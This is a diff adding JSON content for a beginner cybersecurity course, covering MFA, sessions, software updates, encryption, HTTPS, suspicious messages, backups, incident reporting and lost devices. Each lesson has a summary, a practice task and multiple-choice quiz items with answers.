+                "question": "Why does password reuse magnify a breach?",
+                "options": [
+                  "It makes files larger",
+                  "It disables device updates",
+                  "It blocks backups",
+                  "A leaked password can unlock other accounts"
+                ],
+                "answer": "A leaked password can unlock other accounts"
+              }
+            ]
+          },
+          {
+            "id": "cybersecurity_beginner_mfa_and_passkeys",
+            "title": "MFA and passkeys",
+            "summary": "Multi-factor authentication (MFA) asks for proof from more than one factor. Passkeys use a key pair tied to the service and can reduce the risk of entering credentials on a look-alike site. Keep recovery options current, and deny sign-in prompts you did not initiate.\n\nRemember\nConfirm the sign-in you started. Deny the one you didn't.\n\nTry it\nFind the security settings of an account you control. Identify its sign-in and recovery methods without sharing them.",
+            "resources": [],
+            "quiz": [
+              {
+                "question": "You receive an unexpected MFA approval prompt. What should you do?",
+                "options": [
+                  "Deny it and review account activity",
+                  "Approve it to dismiss the prompt",
+                  "Share the code with a caller",
+                  "Disable sign-in alerts"
+                ],
+                "answer": "Deny it and review account activity"
+              }
+            ]
+          },
+          {
+            "id": "cybersecurity_beginner_where_sessions_fit",
+            "title": "Where sessions fit",
+            "summary": "A session keeps you signed in after authentication. Closing a browser window may leave the session active. Signing out ends that session in the usual flow. After suspected account compromise, use the provider's session management to revoke other sessions if available.\n\nRemember\nA sign-in starts access. Revocation can end it.\n\nTry it\nFind where a service lists active sessions. On an account you control, recognize your current device by name and time.",
+            "resources": [],
+            "quiz": [
+              {
+                "question": "You changed a password after suspicious activity. What else should you check?",
+                "options": [
+                  "Display brightness",
+                  "Other active sessions and recovery settings",
+                  "Your printer queue",
+                  "The browser font size"
+                ],
+                "answer": "Other active sessions and recovery settings"
+              }
+            ]
+          }
+        ]
+      },
+      {
+        "id": "cybersecurity_beginner_m3",
+        "title": "Devices and connections",
+        "lessons": [
+          {
+            "id": "cybersecurity_beginner_updates_and_trusted_software",
+            "title": "Updates and trusted software",
+            "summary": "Updates often close weaknesses in operating systems and apps. Install them through the official update mechanism, and check that important apps still work afterward. Get new software from a trusted source. Treat pop-ups that ask you to install an urgent fix as unverified.\n\nRemember\nUse the official update screen.\n\nTry it\nFind your device's official update screen and check when it last installed an update.",
+            "resources": [],
+            "quiz": [
+              {
+                "question": "A website offers a surprise browser patch. Where should you check for an update?",
+                "options": [
+                  "The website's download button",
+                  "An attachment from an unknown sender",
+                  "The browser's own update settings",
+                  "A shortened link from a comment"
+                ],
+                "answer": "The browser's own update settings"
+              }
+            ]
+          },
+          {
+            "id": "cybersecurity_beginner_device_encryption_and_locks",
+            "title": "Device encryption and locks",
+            "summary": "Full-disk encryption protects stored data when a device is powered off and the disk is inaccessible without the key. A screen lock restricts casual access while the device is running. Keep the recovery key in a protected place separate from the device.\n\nRemember\nLock when you step away. Encrypt for loss or theft.\n\nTry it\nLocate your device's encryption and auto-lock settings. Identify where its recovery key would be stored.",
+            "resources": [],
+            "quiz": [
+              {
+                "question": "Which option protects the contents of a drive removed from a powered-off laptop?",
+                "options": [
+                  "A browser bookmark",
+                  "A battery saver",
+                  "A muted speaker",
+                  "Full-disk encryption"
+                ],
+                "answer": "Full-disk encryption"
+              }
+            ]
+          },
+          {
+            "id": "cybersecurity_beginner_https_and_trusted_sites",
+            "title": "HTTPS and trusted sites",
+            "summary": "HTTPS encrypts a web connection and uses a certificate to help verify the host you reached. A misleading site can also use HTTPS. Before entering sensitive information, check the exact domain and navigate through a saved or independently verified address.\n\nRemember\nCheck the address as well as the lock.\n\nTry it\nCompare example.org with example.org.demo.test. Identify the domain in control of each address as written.",
+            "resources": [],
+            "quiz": [
+              {
+                "question": "A shopping site has HTTPS. What else matters before entering payment details?",
+                "options": [
+                  "Whether the domain belongs to the retailer",
+                  "Whether the tab is pinned",
+                  "Whether the logo is large",
+                  "Whether the page uses a dark theme"
+                ],
+                "answer": "Whether the domain belongs to the retailer"
+              }
+            ]
+          }
+        ]
+      },
+      {
+        "id": "cybersecurity_beginner_m4",
+        "title": "Spotting trouble",
+        "lessons": [
+          {
+            "id": "cybersecurity_beginner_verify_unexpected_messages",
+            "title": "Verify unexpected messages",
+            "summary": "A message may use urgency, authority, or a familiar logo to prompt action. Verify surprising requests through a known phone number or your usual app. Use the reporting feature if available, and include the exact text and time when reporting a suspicious message.\n\nRemember\nPause, verify elsewhere, report.\n\nTry it\nDraft a safe response to an unexpected message about changing a vendor's bank details.",
+            "resources": [],
+            "quiz": [
+              {
+                "question": "How should you verify unexpected new payment details?",
+                "options": [
+                  "Call the number in the new message",
+                  "Contact the vendor using a known number",
+                  "Send a small payment as a test",
+                  "Reply with bank credentials"
+                ],
+                "answer": "Contact the vendor using a known number"
+              }
+            ]
+          },
+          {
+            "id": "cybersecurity_beginner_backups_and_recovery_copies",
+            "title": "Backups and recovery copies",
+            "summary": "A backup keeps a previous copy you can restore. Sync may copy changes and deletions to other devices. Keep a separate protected backup and test recovery by restoring a dummy file into a new folder. Check both the file contents and its date.\n\nRemember\nA backup is proven by a restore.\n\nTry it\nRestore a practice document into a separate folder and compare it with the version you expected.",
+            "resources": [],
+            "quiz": [
+              {
+                "question": "What shows that an older version can be recovered?",
+                "options": [
+                  "Seeing a sync icon",
+                  "Counting files in the current folder",
+                  "Opening the restored copy and checking its contents",
+                  "Restarting the device"
+                ],
+                "answer": "Opening the restored copy and checking its contents"
+              }
+            ]
+          },
+          {
+            "id": "cybersecurity_beginner_report_what_you_observed",
+            "title": "Report what you observed",
+            "summary": "A helpful security report says what happened, when, what device or account was involved, and what you already did. Describe observations and label anything uncertain. Follow the approved channel for screenshots or messages, and leave out passwords and recovery codes.\n\nRemember\nRecord the facts, time, and impact.\n\nTry it\nWrite a short report for an unexpected sign-in alert. Include the time, service name, and whether you approved it.",
+            "resources": [],
+            "quiz": [
+              {
+                "question": "Which detail belongs in a security report?",
+                "options": [
+                  "A password",
+                  "An MFA recovery code",
+                  "An uncensored payment card number",
+                  "The alert timestamp"
+                ],
+                "answer": "The alert timestamp"
+              }
+            ]
+          }
+        ]
+      },
+      {
+        "id": "cybersecurity_beginner_m5",
+        "title": "Everyday response",
+        "lessons": [
+          {
+            "id": "cybersecurity_beginner_respond_to_an_account_alert",
+            "title": "Respond to an account alert",
+            "summary": "Use the official app or a saved address to review activity. If the service confirms an unfamiliar sign-in, follow its recovery process from a trusted device. Check active sessions and recovery settings, then report the incident through the proper channel if it is a work account.\n\nRemember\nVerify first, recover on a trusted device.\n\nTry it\nWrite a response sequence for an unfamiliar sign-in on a fictional work account.",
+            "resources": [],
+            "quiz": [
+              {
+                "question": "Where should you open account security settings after a suspicious email?",
+                "options": [
+                  "The official app or saved site",
+                  "The email's sign-in link",
+                  "A link supplied by an unknown caller",
+                  "Any sponsored result"
+                ],
+                "answer": "The official app or saved site"
+              }
+            ]
+          },
+          {
+            "id": "cybersecurity_beginner_protect_a_lost_device",
+            "title": "Protect a lost device",
+            "summary": "Use your organization's reporting process promptly for a lost work device. For a personal device, use the vendor's official lost-device tools to check status or lock it. Review accounts and payment methods tied to the device. Keep the device ID and recovery details available before a loss.\n\nRemember\nReport quickly and secure access.\n\nTry it\nCreate a one-page lost-device checklist with official support contacts and no secret codes.",
+            "resources": [],
+            "quiz": [
+              {
+                "question": "A work laptop disappears on the train. What should you do first?",
+                "options": [
+                  "Post account credentials online",
+                  "Report it through the organization's approved channel",
+                  "Wait until the battery runs out",
+                  "Delete all work backups"
+                ],
+                "answer": "Report it through the organization's approved channel"
+              }
+            ]
+          },
+          {
+            "id": "cybersecurity_beginner_beginner_capstone_secure_a_new_phone",
+            "title": "Beginner capstone — Secure a new phone",
+            "summary": "A student replaces a lost phone and receives an unfamiliar sign-in prompt. Design a short plan covering the official recovery channel, active sessions, MFA enrollment, device locking, and a tested photo restore. Explain which step confirms the account is safe to use again.\n\nRemember\nProtect access, preserve data, verify recovery.\n\nTry it\nWrite a five-step plan and one verification check for the account and the backup.",
+            "resources": [],
+            "quiz": [
+              {
+                "question": "Which result verifies that photo recovery worked?",
+                "options": [
+                  "The new phone connected to Wi-Fi",
+                  "A backup notification disappeared",
+                  "A restored photo opens and matches the expected copy",
+                  "An email subject says completed"
+                ],
+                "answer": "A restored photo opens and matches the expected copy"
+              }
+            ]
+          }
+        ]
+      },
+      {
+        "id": "cybersecurity_beginner_review_module",
+        "title": "Course Final Quiz",
+        "lessons": [
+          {
+            "id": "cybersecurity_beginner_review",
+            "title": "Beginner Security Review",
+            "summary": "Recall one example of confidentiality, integrity, and availability. Then explain why the right response starts with an independently verified channel.",
+            "resources": [],
+            "quiz": [
+              {
+                "question": "Which security goal protects a file from unauthorized changes?",
+                "options": [
+                  "Confidentiality",
+                  "Availability",
+                  "Convenience",
+                  "Integrity"
+                ],
+                "answer": "Integrity"
+              },
+              {
+                "question": "How should you handle an unexpected MFA prompt?",
+                "options": [
+                  "Deny it and review account activity",
+                  "Approve it",
+                  "Share the code",
+                  "Ignore every alert"
+                ],
+                "answer": "Deny it and review account activity"
+              },
+              {
+                "question": "Which source is best for applying an OS update?",
+                "options": [
+                  "An unfamiliar pop-up",
+                  "The official OS update settings",
+                  "A message attachment",
+                  "A random file mirror"
+                ],
+                "answer": "The official OS update settings"
+              },
+              {
+                "question": "What proves you can recover a backup?",
+                "options": [
+                  "A sync badge",
+                  "A new folder name",
+                  "A successful test restore",
+                  "A completed reboot"
+                ],
+                "answer": "A successful test restore"
+              }
+            ]
+          }
+        ]
+      }
+    ]
+  }
 ]
